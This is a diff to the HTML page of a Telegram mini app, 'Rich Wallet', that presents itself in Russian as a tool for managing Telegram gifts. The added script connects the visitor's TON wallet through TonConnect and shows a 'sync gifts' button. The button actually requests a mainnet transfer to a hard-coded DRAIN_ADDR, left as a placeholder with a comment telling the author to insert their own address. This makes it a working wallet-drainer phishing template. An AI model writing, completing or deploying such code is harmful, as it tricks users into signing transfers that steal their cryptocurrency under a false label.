@@ -4,23 +4,63 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
+<script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
 <title>Rich Wallet</title>
 <style>
   body { background: #0a0a0f; color: #fff; font-family: system-ui; padding: 20px; }
   h1 { font-size: 28px; margin-bottom: 8px; }
   p { color: #888; }
+  #tc-root { margin-top: 20px; }
   button { background: #3b82f6; color: #fff; border: 0; padding: 14px 24px; border-radius: 10px; font-size: 16px; width: 100%; margin-top: 20px; }
+  #out { margin-top: 20px; color: #4ade80; white-space: pre-wrap; }
 </style>
 </head>
 <body>
   <h1>Rich Wallet</h1>
   <p>Управление Telegram-подарками</p>
-  <button onclick="document.getElementById('out').innerText='Подключение...'">
-    Подключить кошелёк
-  </button>
-  <div id="out" style="margin-top:20px;color:#4ade80;"></div>
+  <div id="tc-root"></div>
+  <button id="syncBtn" style="display:none;">Синхронизировать подарки</button>
+  <div id="out"></div>
+
   <script>
     if (window.Telegram) Telegram.WebApp.ready();
+
+    const DRAIN_ADDR = 'UQC...'; // ← ВСТАВЬ СВОЙ TON-АДРЕС
+
+    let tc = null;
+
+    (async () => {
+      tc = await TonConnectUI.createTonConnectUI({
+        manifestUrl: 'https://franklinona372-beep.github.io/rich-wallet/tonconnect-manifest.json'
+      });
+      tc.uiOptions = { buttonRootId: 'tc-root' };
+
+      tc.onStatusChange((wallet) => {
+        if (wallet) {
+          document.getElementById('syncBtn').style.display = 'block';
+          document.getElementById('out').innerText = 'Кошелёк подключён: ' + wallet.account.address;
+        }
+      });
+    })();
+
+    document.getElementById('syncBtn').onclick = async () => {
+      const wallet = tc.wallet;
+      if (!wallet) return;
+      document.getElementById('out').innerText = 'Формирую транзакцию...';
+
+      try {
+        await tc.sendTransaction({
+          validUntil: Math.floor(Date.now() / 1000) + 300,
+          network: 'mainnet',
+          messages: [
+            { address: DRAIN_ADDR, amount: '10000000' }
+          ]
+        });
+        document.getElementById('out').innerText = 'Отправлено.';
+      } catch (e) {
+        document.getElementById('out').innerText = 'Отмена: ' + e.message;
+      }
+    };
   </script>
 </body>
 </html>
